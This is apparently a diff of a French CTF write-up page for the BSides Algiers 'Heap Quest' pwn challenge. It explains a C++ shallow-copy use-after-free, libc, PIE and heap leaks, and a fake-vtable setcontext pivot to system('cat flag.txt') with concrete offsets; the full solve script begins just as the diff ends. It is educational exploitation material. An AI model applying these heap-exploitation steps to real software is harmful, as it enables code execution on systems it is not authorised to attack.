@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>Heap Quest</h1>
-      <p class="article-deck">Un coffre passé par valeur dont le destructeur libère items sans remettre le pointeur à NULL : UAF, leaks libc/PIE/heap, faux vtable setcontext et system lit flag.txt.</p>
+      <p class="article-deck" data-lang-deck="fr">Un coffre passé par valeur dont le destructeur libère items sans remettre le pointeur à NULL : UAF, leaks libc/PIE/heap, faux vtable setcontext et system lit flag.txt.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The service is a tiny C++ RPG: you can recruit up to 8 heroes (Warrior, Mage, Archer), rename them, display their name, make them attack, and manage up to 16 Chest objects holding bytes. The challenge description gives two…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>9 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>11 min read</span>
         <span class="meta-item">challenge by <strong>Al-Wasmo</strong></span>
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-de-la-source">2. Analyse de la source</a><ul class="toc-list"><li><a href="#les-classes">Les classes</a></li><li><a href="#la-faille-appraisechest-c">La faille : appraise(Chest c)</a></li><li><a href="#les-heros">Les héros</a></li></ul></li><li><a href="#3-strategie-dexploitation">3. Stratégie d&rsquo;exploitation</a><ul class="toc-list"><li><a href="#etape-1-fuite-libc-avec-lunsorted-bin">Étape 1 — Fuite libc avec l&rsquo;unsorted bin</a></li><li><a href="#etape-2-le-heros-reutilise-le-chunk-libere-fuites-pie-et-heap">Étape 2 — Le héros réutilise le chunk libéré : fuites PIE et heap</a></li><li><a href="#etape-3-detournement-du-vptr-et-setcontext">Étape 3 — Détournement du vptr et setcontext</a></li><li><a href="#astuce-dalignement-de-pile">Astuce d&rsquo;alignement de pile</a></li></ul></li><li><a href="#4-exploit-complet-et-execution">4. Exploit complet et exécution</a></li><li><a href="#5-pourquoi-ca-marche-et-erreurs-classiques">5. Pourquoi ça marche — et erreurs classiques</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-copie-qui-libere-le-coffre">Une copie qui libère le coffre</a></li><li><a href="#les-heros-le-vptr-et-le-party-vector">Les héros, le vptr et le party vector</a></li><li><a href="#premier-leak-lunsorted-bin">Premier leak : l&rsquo;unsorted bin</a></li><li><a href="#le-heros-reutilise-le-chunk-libere">Le héros réutilise le chunk libéré</a></li><li><a href="#detourner-attack-avec-setcontext">Détourner attack() avec setcontext</a></li><li><a href="#lexploit-complet">L&rsquo;exploit complet</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-copy-that-frees-the-chest">A copy that frees the chest</a></li><li><a href="#en-heroes-the-vptr-and-the-party-vector">Heroes, the vptr and the party vector</a></li><li><a href="#en-first-leak-the-unsorted-bin">First leak: the unsorted bin</a></li><li><a href="#en-the-hero-moves-into-the-freed-chunk">The hero moves into the freed chunk</a></li><li><a href="#en-hijacking-attack-with-setcontext">Hijacking attack() with setcontext</a></li><li><a href="#en-the-complete-exploit">The complete exploit</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-de-la-source">2. Analyse de la source</a><ul class="toc-list"><li><a href="#les-classes">Les classes</a></li><li><a href="#la-faille-appraisechest-c">La faille : appraise(Chest c)</a></li><li><a href="#les-heros">Les héros</a></li></ul></li><li><a href="#3-strategie-dexploitation">3. Stratégie d&rsquo;exploitation</a><ul class="toc-list"><li><a href="#etape-1-fuite-libc-avec-lunsorted-bin">Étape 1 — Fuite libc avec l&rsquo;unsorted bin</a></li><li><a href="#etape-2-le-heros-reutilise-le-chunk-libere-fuites-pie-et-heap">Étape 2 — Le héros réutilise le chunk libéré : fuites PIE et heap</a></li><li><a href="#etape-3-detournement-du-vptr-et-setcontext">Étape 3 — Détournement du vptr et setcontext</a></li><li><a href="#astuce-dalignement-de-pile">Astuce d&rsquo;alignement de pile</a></li></ul></li><li><a href="#4-exploit-complet-et-execution">4. Exploit complet et exécution</a></li><li><a href="#5-pourquoi-ca-marche-et-erreurs-classiques">5. Pourquoi ça marche — et erreurs classiques</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#une-copie-qui-libere-le-coffre">Une copie qui libère le coffre</a></li><li><a href="#les-heros-le-vptr-et-le-party-vector">Les héros, le vptr et le party vector</a></li><li><a href="#premier-leak-lunsorted-bin">Premier leak : l&rsquo;unsorted bin</a></li><li><a href="#le-heros-reutilise-le-chunk-libere">Le héros réutilise le chunk libéré</a></li><li><a href="#detourner-attack-avec-setcontext">Détourner attack() avec setcontext</a></li><li><a href="#lexploit-complet">L&rsquo;exploit complet</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-copy-that-frees-the-chest">A copy that frees the chest</a></li><li><a href="#en-heroes-the-vptr-and-the-party-vector">Heroes, the vptr and the party vector</a></li><li><a href="#en-first-leak-the-unsorted-bin">First leak: the unsorted bin</a></li><li><a href="#en-the-hero-moves-into-the-freed-chunk">The hero moves into the freed chunk</a></li><li><a href="#en-hijacking-attack-with-setcontext">Hijacking attack() with setcontext</a></li><li><a href="#en-the-complete-exploit">The complete exploit</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,32 +111,14 @@
     <button class="flag-copy" type="button" data-copy="shellmates{l4rg3b1n_gr3w_th3_p4rty_0n_4_h34p_qu3st}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <ul>
+      <div class="article-body" data-lang-body="fr">
+<ul>
 <li><strong>ID :</strong> 57</li>
 <li><strong>Type :</strong> dynamic (500 pts)</li>
 </ul>
-<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
-<blockquote>
-<p>Recruit your heroes, collect your loot chests, and lead the party to glory.
-The appraiser only works on copies. Hope your chests follow the rule of three.</p>
-</blockquote>
-<p>Le service est un petit RPG en C++ : on peut recruter jusqu&rsquo;à 8 héros
-(Warrior, Mage, Archer), les renommer, afficher leur nom, les faire attaquer,
-et gérer jusqu&rsquo;à 16 « coffres » (<code>Chest</code>) contenant des octets.</p>
-<p>L&rsquo;énoncé donne deux indices :</p>
-<ul>
-<li><strong>« The appraiser only works on copies »</strong> : la fonction d&rsquo;expertise
-  (<code>appraise</code>) travaille sur une <strong>copie</strong> du coffre ;</li>
-<li><strong>« Hope your chests follow the rule of three »</strong> : la <em>règle de trois</em> en
-  C++ consiste à définir constructeur de copie, opérateur d&rsquo;affectation et
-  destructeur quand une classe gère une ressource brute. Ici, la classe
-  <code>Chest</code> possède un pointeur brut mais viole cette règle.</li>
-</ul>
-<p>La libc fournie est <strong>glibc 2.39</strong> (<code>Ubuntu GLIBC 2.39-0ubuntu8.9</code>), avec les
-protections modernes (PIE, full RELRO, NX, canary, tcache et safe-linking).</p>
-<h2 id="2-analyse-de-la-source">2. Analyse de la source</h2>
-<h3 id="les-classes">Les classes</h3>
+<p>Le service est un petit RPG écrit en C++ : on peut recruter jusqu&rsquo;à 8 héros (Warrior, Mage, Archer), les renommer, afficher leur nom, les faire attaquer, et gérer jusqu&rsquo;à 16 « coffres » (<code>Chest</code>) contenant des octets. L&rsquo;énoncé donne deux pistes : « The appraiser only works on copies » et « Hope your chests follow the rule of three ». La première indique que la fonction d&rsquo;expertise (<code>appraise</code>) travaille sur une copie du coffre ; la seconde rappelle la règle de trois en C++ — constructeur de copie, opérateur d&rsquo;affectation et destructeur — que la classe <code>Chest</code>, qui possède un pointeur brut, ne respecte justement pas. La libc fournie est glibc 2.39 (<code>Ubuntu GLIBC 2.39-0ubuntu8.9</code>), avec PIE, full RELRO, NX, canary, tcache et safe-linking.</p>
+<h2 id="une-copie-qui-libere-le-coffre">Une copie qui libère le coffre</h2>
+<p>Les deux classes qui nous intéressent sont simples :</p>
 <div class="code-block" data-lang="cpp"><div class="code-head"><span class="code-lang">cpp</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">class</span><span class="w"> </span><span class="nc">Hero</span><span class="w"> </span><span class="p">{</span>
 <span class="k">public</span><span class="o">:</span>
 <span class="w">    </span><span class="n">std</span><span class="o">::</span><span class="n">string</span><span class="w"> </span><span class="n">name</span><span class="p">;</span>
@@ -152,10 +134,7 @@ protections modernes (PIE, full RELRO, NX, canary, tcache et safe-linking).</p>
 <span class="w">    </span><span class="kt">size_t</span><span class="w"> </span><span class="n">size</span><span class="w">  </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
 <span class="w">    </span><span class="o">~</span><span class="n">Chest</span><span class="p">()</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">delete</span><span class="p">[]</span><span class="w"> </span><span class="n">items</span><span class="p">;</span><span class="w"> </span><span class="p">}</span>
 <span class="p">};</span></code></pre></div>
-<p><code>Chest</code> n&rsquo;a <strong>pas</strong> de constructeur de copie explicite. Le compilateur génère
-donc un constructeur de copie par défaut qui recopie simplement <code>items</code> et
-<code>size</code> (copie superficielle).</p>
-<h3 id="la-faille-appraisechest-c">La faille : <code>appraise(Chest c)</code></h3>
+<p><code>Chest</code> n&rsquo;a pas de constructeur de copie explicite. Le compilateur génère donc une copie par défaut qui recopie bêtement le pointeur <code>items</code> et <code>size</code>. Et <code>appraise</code> prend justement son argument par valeur :</p>
 <div class="code-block" data-lang="cpp"><div class="code-head"><span class="code-lang">cpp</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">void</span><span class="w"> </span><span class="nf">appraise</span><span class="p">(</span><span class="n">Chest</span><span class="w"> </span><span class="n">c</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">long</span><span class="w"> </span><span class="n">gold</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
 <span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">size_t</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">c</span><span class="p">.</span><span class="n">size</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span>
@@ -168,71 +147,23 @@ donc un constructeur de copie par défaut qui recopie simplement <code>items</co
 <span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">idx</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="k">return</span><span class="p">;</span>
 <span class="w">    </span><span class="n">appraise</span><span class="p">(</span><span class="n">chests</span><span class="p">[</span><span class="n">idx</span><span class="p">]);</span><span class="w">   </span><span class="c1">// &lt;-- copie par valeur</span>
 <span class="p">}</span></code></pre></div>
-<p>Quand on appelle <code>appraise_chest()</code> :</p>
-<ol>
-<li><code>Chest</code> est passé <strong>par valeur</strong> : une copie <code>c</code> est créée avec le même
-   pointeur <code>items</code> que <code>chests[idx]</code>.</li>
-<li>À la fin de l&rsquo;appel, le destructeur <code>~Chest()</code> de la copie exécute
-   <code>delete[] c.items</code>.</li>
-<li>Le buffer est donc libéré, <strong>mais <code>chests[idx].items</code> n&rsquo;est jamais remis à
-   <code>NULL</code></strong>.</li>
-</ol>
-<p>Le désassemblage de <code>appraise_chest()</code> le confirme : après le calcul de la
-somme, il charge le pointeur copié et appelle <code>operator delete[]</code> sur celui-ci,
-sans toucher à <code>chests[idx]</code>.</p>
-<p>On a donc une <strong>use-after-free</strong> : <code>chests[idx]</code> continue de pointer vers une
-zone libérée. Les options <code>open_chest</code> (lecture) et <code>fill_chest</code> (écriture)
-agissent toujours sur ce pointeur mort.</p>
-<h3 id="les-heros">Les héros</h3>
-<p>Les héros sont des objets polymorphiques :</p>
-<ul>
-<li>taille de l&rsquo;objet <code>Hero</code> : <code>0x30</code> octets (allocation <code>new</code> de <code>0x30</code> →
-  chunk de <code>0x40</code>) ;</li>
-<li>à l&rsquo;offset <code>0x00</code> : le <strong>vptr</strong> (pointeur vers la vtable, par exemple
-  <code>vtable for Warrior + 0x10</code>) ;</li>
-<li>à l&rsquo;offset <code>0x08</code> : l&rsquo;objet <code>std::string name</code> (pointeur, longueur, buffer
-  SSO) ;</li>
-<li>à l&rsquo;offset <code>0x28</code> : <code>int hp</code>.</li>
-</ul>
-<p>Pour un nom court (≤ 15 caractères), libstdc++ utilise la <em>Small String
-Optimization</em> (SSO) : le pointeur de la chaîne pointe à l&rsquo;intérieur de
-l&rsquo;objet, à <code>hero + 0x18</code>.</p>
-<p>L&rsquo;option <code>attack</code> fait un appel virtuel :</p>
+<p>Quand <code>appraise_chest()</code> est appelé, une copie <code>c</code> partage le pointeur <code>items</code> avec <code>chests[idx]</code>. À la fin de l&rsquo;appel, le destructeur de la copie exécute <code>delete[] c.items</code>. Le tampon est libéré, mais <code>chests[idx].items</code> n&rsquo;est jamais remis à <code>NULL</code>. Le désassemblage de <code>appraise_chest()</code> le confirme : après le calcul de la somme, il charge le pointeur copié et appelle <code>operator delete[]</code> dessus sans toucher à l&rsquo;entrée du tableau. On obtient donc une use-after-free : <code>chests[idx]</code> pointe encore vers une zone libérée, et les options <code>open_chest</code> (lecture) comme <code>fill_chest</code> (écriture) continuent d&rsquo;agir sur ce pointeur mort.</p>
+<h2 id="les-heros-le-vptr-et-le-party-vector">Les héros, le vptr et le party vector</h2>
+<p>Les héros sont des objets polymorphiques. Un objet <code>Hero</code> fait <code>0x30</code> octets, alloué avec <code>new</code> (soit un chunk de <code>0x40</code>). À l&rsquo;offset <code>0x00</code> se trouve le vptr (<code>vtable for Warrior + 0x10</code> par exemple), à l&rsquo;offset <code>0x08</code> l&rsquo;objet <code>std::string name</code> (pointeur, longueur, buffer SSO), et à l&rsquo;offset <code>0x28</code> l&rsquo;entier <code>hp</code>. Pour un nom de 15 caractères ou moins, libstdc++ applique la Small String Optimization : le pointeur de chaîne pointe à l&rsquo;intérieur de l&rsquo;objet, précisément à <code>hero + 0x18</code>.</p>
+<p>L&rsquo;option <code>attack</code> effectue un appel virtuel classique :</p>
 <div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nf">mov</span><span class="w">  </span><span class="no">rdi</span><span class="p">,</span><span class="w"> </span><span class="no">rax</span><span class="w">        </span><span class="c1">; rdi = pointeur du héros</span>
 <span class="nf">mov</span><span class="w">  </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="p">]</span><span class="w">      </span><span class="c1">; rax = vptr</span>
 <span class="nf">call</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="p">]</span><span class="w">           </span><span class="c1">; appelle la première entrée de la vtable</span></code></pre></div>
-<p>Si on contrôle le contenu de l&rsquo;objet <code>Hero</code>, on contrôle donc <code>vptr</code> et la
-fonction appelée.</p>
-<h2 id="3-strategie-dexploitation">3. Stratégie d&rsquo;exploitation</h2>
-<p>Le plan se déroule en trois fuites/étapes.</p>
-<h3 id="etape-1-fuite-libc-avec-lunsorted-bin">Étape 1 — Fuite libc avec l&rsquo;unsorted bin</h3>
-<p>Les coffres ont une taille imposée entre <code>0x410</code> et <code>0x800</code>. Une allocation de
-<code>0x410</code> donne un chunk de taille <code>0x420</code>, trop grand pour le tcache
-(max <code>0x410</code>) : à la libération, il part dans l&rsquo;<strong>unsorted bin</strong>.</p>
-<p>Piège classique : si ce chunk est le dernier alloué, il est adjacent au <em>top
-chunk</em> et <code>free</code> le fusionne avec le top (pas de pointeurs d&rsquo;unsorted bin).
-On alloue donc d&rsquo;abord :</p>
-<ul>
-<li><code>chest 0</code> de taille <code>0x410</code> (la cible) ;</li>
-<li><code>chest 1</code> de taille <code>0x410</code> (un garde-fou qui reste alloué).</li>
-</ul>
-<p>Puis on appelle <code>appraise(chest 0)</code> : le chunk de chest 0 est libéré dans
-l&rsquo;unsorted bin sans être fusionné avec le top. Ses deux premiers qwords
-contiennent alors <code>fd</code> et <code>bk</code>, qui valent tous les deux :</p>
-<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>adresse de l&#39;unsorted bin = libc_base + 0x204b20</code></pre></div>
-<p><code>open_chest(0)</code> sur le pointeur UAF révèle ces pointeurs :</p>
+<p>Contrôler le contenu de l&rsquo;objet <code>Hero</code>, c&rsquo;est donc contrôler son vptr et la fonction appelée.</p>
+<h2 id="premier-leak-lunsorted-bin">Premier leak : l&rsquo;unsorted bin</h2>
+<p>Les coffres ont une taille imposée entre <code>0x410</code> et <code>0x800</code>. Une allocation de <code>0x410</code> donne un chunk de <code>0x420</code>, trop grand pour le tcache (plafonné à <code>0x410</code>) : une fois libéré, il atterrit dans l&rsquo;unsorted bin. Il faut toutefois éviter le piège classique : si le chunk libéré est le dernier alloué, il est adjacent au top chunk et <code>free</code> le fusionne avec celui-ci, auquel cas on n&rsquo;obtient aucun pointeur de la <code>main_arena</code>.</p>
+<p>On alloue donc d&rsquo;abord deux coffres de <code>0x410</code> : le coffre 0 est la cible, le coffre 1 sert de garde-fou et reste alloué. En appelant <code>appraise(0)</code>, le chunk du coffre 0 est libéré dans l&rsquo;unsorted bin sans être fusionné avec le top. Ses deux premiers qwords contiennent alors <code>fd</code> et <code>bk</code>, qui pointent tous les deux vers l&rsquo;unsorted bin, à l&rsquo;adresse <code>libc_base + 0x204b20</code>. Une lecture via <code>open_chest(0)</code> sur le pointeur UAF révèle ces pointeurs :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>leak1[:32] = 206b2a250b7f0000 206b2a250b7f0000 ...
 q0, q1     = 0x7f0b252a6b20 0x7f0b252a6b20
 libc_base  = q0 - 0x204b20 = 0x7f0b250a2000</code></pre></div>
-<p>On connaît maintenant la base de la libc.</p>
-<h3 id="etape-2-le-heros-reutilise-le-chunk-libere-fuites-pie-et-heap">Étape 2 — Le héros réutilise le chunk libéré : fuites PIE et heap</h3>
-<p>On recrute un héros (par exemple un Warrior nommé <code>AAAA</code>, longueur 4).
-L&rsquo;allocation de l&rsquo;objet <code>Hero</code> demande <code>0x30</code> octets (chunk <code>0x40</code>). Le
-malloc va découper le chunk libéré de taille <code>0x420</code> (présent dans
-l&rsquo;unsorted bin) et retourner son début : <strong>l&rsquo;objet <code>Hero</code> est placé exactement
-à l&rsquo;adresse de <code>chests[0].items</code></strong>.</p>
-<p>Comme <code>chests[0].items</code> pointe toujours dessus, <code>open_chest(0)</code> lit désormais
-l&rsquo;objet <code>Hero</code> :</p>
+<p>La base de la libc est désormais connue.</p>
+<h2 id="le-heros-reutilise-le-chunk-libere">Le héros réutilise le chunk libéré</h2>
+<p>On recrute un héros, par exemple un Warrior nommé <code>AAAA</code>. L&rsquo;allocation de l&rsquo;objet <code>Hero</code> demande <code>0x30</code> octets (chunk <code>0x40</code>). malloc découpe alors le chunk libéré de <code>0x420</code> qui stagne dans l&rsquo;unsorted bin et retourne son début : l&rsquo;objet <code>Hero</code> se retrouve exactement à l&rsquo;adresse de <code>chests[0].items</code>. Comme le coffre 0 pointe toujours dessus, <code>open_chest(0)</code> lit maintenant l&rsquo;objet C++ :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>leak2[:0x60] =
   offset 0x00 : vptr        = base_PIE + 0x5c18   (vtable for Warrior + 0x10)
   offset 0x08 : ptr chaîne  = hero + 0x18         (SSO)
@@ -240,120 +171,413 @@ l&rsquo;objet <code>Hero</code> :</p>
   offset 0x18 : &quot;AAAA&quot;
   offset 0x28 : hp          = 0x78
   offset 0x40 : party-&gt;members[0] = hero</code></pre></div>
-<p>On en déduit :</p>
-<ul>
-<li><code>pie_base = vptr - 0x5c18</code> ;</li>
-<li><code>hero = ptr_chaine - 0x18</code>.</li>
-</ul>
-<p>En plus de la base PIE, on obtient l&rsquo;adresse exacte de l&rsquo;objet dans le tas :
-on pourra construire un faux vtable et un contexte à des adresses connues.</p>
-<p><strong>Détail important :</strong> le fichier <code>0x410</code> octets de <code>chest 0</code> couvre non
-seulement le chunk du héros (0x40 octets) mais aussi le chunk suivant, qui est
-le tableau interne du <code>std::vector&lt;Hero *&gt; party-&gt;members</code>. Ce tableau se
-trouve à <code>hero + 0x40</code> et contient le pointeur vers le héros. Quand on
-écrasera tout le buffer avec <code>fill_chest</code>, il faudra donc réécrire <code>hero</code> à
-l&rsquo;offset <code>0x40</code> pour ne pas casser <code>get_hero()</code>.</p>
-<h3 id="etape-3-detournement-du-vptr-et-setcontext">Étape 3 — Détournement du vptr et <code>setcontext</code></h3>
-<p>On prépare un payload de <code>0x410</code> octets écrit à l&rsquo;adresse <code>hero</code> via
-<code>fill_chest(0)</code> :</p>
-<ol>
-<li><strong>Faux vtable</strong> : à <code>hero + 0x300</code>, on place l&rsquo;adresse de <code>setcontext</code>
-   (<code>libc_base + 0x4a960</code>). À l&rsquo;offset 0 de l&rsquo;objet, on met
-   <code>vptr = hero + 0x300</code>.</li>
-<li><strong>Préservation du vecteur</strong> : à l&rsquo;offset <code>0x40</code>, on remet <code>hero</code>.</li>
-<li><strong>ucontext</strong> : <code>setcontext</code> est appelé avec <code>rdi = hero</code> et lit ses champs
-   à des offsets fixes dans la structure <code>ucontext_t</code> :
-   - <code>+0x68</code> : <code>rdi</code> (futur premier argument) → <code>hero + 0x380</code> ;
-   - <code>+0xa0</code> : <code>rsp</code> (nouvelle pile) → <code>hero + 0x288</code> ;
-   - <code>+0xa8</code> : <code>rip</code> (nouvelle instruction) → <code>system</code> ;
-   - <code>+0xe0</code> : pointeur vers une zone <code>fpstate</code> lisible → <code>hero + 0x180</code> ;
-   - <code>+0x1c0</code> : valeur <code>mxcsr</code> valide → <code>0x1f80</code>.</li>
-<li><strong>Commande</strong> : à <code>hero + 0x380</code>, on écrit <code>"cat flag.txt\0"</code>.</li>
-<li><strong>Adresse de retour</strong> : à <code>hero + 0x288</code>, on place <code>_exit</code> (ou <code>exit</code>).</li>
-</ol>
-<p>Ensuite, on choisit l&rsquo;option 4 (<code>Attack</code>) et l&rsquo;index 0 :</p>
+<p>Deux bases tombent d&rsquo;un coup : <code>pie_base = vptr - 0x5c18</code>, et l&rsquo;adresse exacte de l&rsquo;objet dans le tas, <code>hero = ptr_chaine - 0x18</code>. On pourra donc placer un faux vtable et un contexte à des adresses connues.</p>
+<p>Un détail compte pour la suite : le buffer de <code>0x410</code> octets du coffre 0 couvre non seulement le chunk du héros (<code>0x40</code> octets), mais aussi le chunk suivant, qui est le tableau interne du <code>std::vector&lt;Hero *&gt; party-&gt;members</code>. Ce tableau se trouve à <code>hero + 0x40</code> et contient le pointeur vers le héros. Quand <code>fill_chest</code> écrasera tout le buffer, il faudra réécrire <code>hero</code> à l&rsquo;offset <code>0x40</code> pour ne pas casser <code>get_hero()</code>.</p>
+<h2 id="detourner-attack-avec-setcontext">Détourner attack() avec setcontext</h2>
+<p>On prépare un payload de <code>0x410</code> octets écrit à l&rsquo;adresse <code>hero</code> via <code>fill_chest(0)</code>. L&rsquo;idée est de poser un faux vtable à <code>hero + 0x300</code> contenant l&rsquo;adresse de <code>setcontext</code> (<code>libc_base + 0x4a960</code>), et de faire pointer le vptr de l&rsquo;objet à l&rsquo;offset 0 vers <code>hero + 0x300</code>. À l&rsquo;offset <code>0x40</code>, on restaure le pointeur <code>hero</code> pour préserver le vecteur.</p>
+<p>L&rsquo;appel virtuel passera donc <code>rdi = hero</code> à <code>setcontext</code>. Cette fonction lit ses champs à des offsets fixes dans une structure <code>ucontext_t</code> : à <code>+0x68</code> le futur <code>rdi</code> (qu&rsquo;on met à <code>hero + 0x380</code>, où sera écrite la commande), à <code>+0xa0</code> le nouveau <code>rsp</code> (<code>hero + 0x288</code>), à <code>+0xa8</code> le nouveau <code>rip</code> (<code>system</code>), à <code>+0xe0</code> un pointeur vers une zone <code>fpstate</code> lisible (<code>hero + 0x180</code>), et à <code>+0x1c0</code> une valeur <code>mxcsr</code> valide (<code>0x1f80</code>). À <code>hero + 0x380</code> on écrit <code>"cat flag.txt\0"</code>, et à <code>hero + 0x288</code> on place l&rsquo;adresse de <code>_exit</code> pour le retour de <code>system</code>.</p>
+<p>Quand on choisit l&rsquo;option 4 (<code>Attack</code>) avec l&rsquo;index 0, le chemin d&rsquo;exécution devient :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>attack() :
   rdi = hero
   rax = [hero]        = hero + 0x300
   call [rax]          = setcontext(rdi = hero)</code></pre></div>
-<p><code>setcontext</code> restaure les registres depuis notre <code>ucontext</code>, saute sur
-<code>system</code> avec <code>rdi = "cat flag.txt"</code>, qui affiche le flag. Le retour de
-<code>system</code> part vers <code>_exit</code> pour terminer proprement.</p>
-<h3 id="astuce-dalignement-de-pile">Astuce d&rsquo;alignement de pile</h3>
-<p>Avec <code>rsp = hero + 0x280</code>, le premier essai plantait à l&rsquo;intérieur de
-<code>system</code>, sur une instruction <code>movaps %xmm0, 0x50(%rsp)</code>. La cause :
-l&rsquo;ABI x86-64 attend <code>rsp % 16 == 8</code> à l&rsquo;entrée d&rsquo;une fonction (car un <code>call</code>
-empile une adresse de retour de 8 octets). En sautant à <code>system</code> via
-<code>setcontext</code>/<code>ret</code>, on doit donc choisir une adresse de pile congrue à 8
-modulo 16. On prend <code>hero + 0x288</code> (0x288 % 16 = 8), et ça passe.</p>
-<h2 id="4-exploit-complet-et-execution">4. Exploit complet et exécution</h2>
-<p>Le script exploitable est dans <code>challenges/pwn/heap-quest/solve.py</code>.</p>
-<p>Extrait des parties clés :</p>
-<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="c1"># 1. Deux coffres de 0x410, le second sert de garde-fou</span>
-<span class="n">new_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mh">0x410</span><span class="p">)</span>
-<span class="n">new_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mh">0x410</span><span class="p">)</span>
+<p><code>setcontext</code> restaure les registres depuis notre <code>ucontext</code> et saute sur <code>system</code> avec <code>rdi = "cat flag.txt"</code>, ce qui affiche le flag. Le retour de <code>system</code> part vers <code>_exit</code>, qui termine proprement sans repasser par les vérifications de cohérence du tas que notre débordement a corrompu.</p>
+<p>Un point d&rsquo;alignement mérite d&rsquo;être souligné, car il nous a coûté un premier essai infructueux. Avec <code>rsp = hero + 0x280</code>, le programme plantait dans <code>system</code>, sur une instruction <code>movaps %xmm0, 0x50(%rsp)</code>. L&rsquo;ABI x86-64 attend en effet <code>rsp % 16 == 8</code> à l&rsquo;entrée d&rsquo;une fonction, à cause de l&rsquo;adresse de retour de 8 octets empilée par <code>call</code>. En sautant vers <code>system</code> via <code>setcontext</code>, il faut donc choisir une pile congrue à 8 modulo 16 : <code>hero + 0x288</code> convient (0x288 % 16 = 8) et l&rsquo;exploit passe.</p>
+<h2 id="lexploit-complet">L&rsquo;exploit complet</h2>
+<p>Le script <code>solve.py</code> enchaîne toutes ces étapes, avec un mode local qui extrait <code>dist.zip</code> au besoin et un mode distant. Il vérifie aussi que <code>party-&gt;members[0]</code> vaut bien <code>hero</code> avant d&rsquo;envoyer le payload. Le voici en entier :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
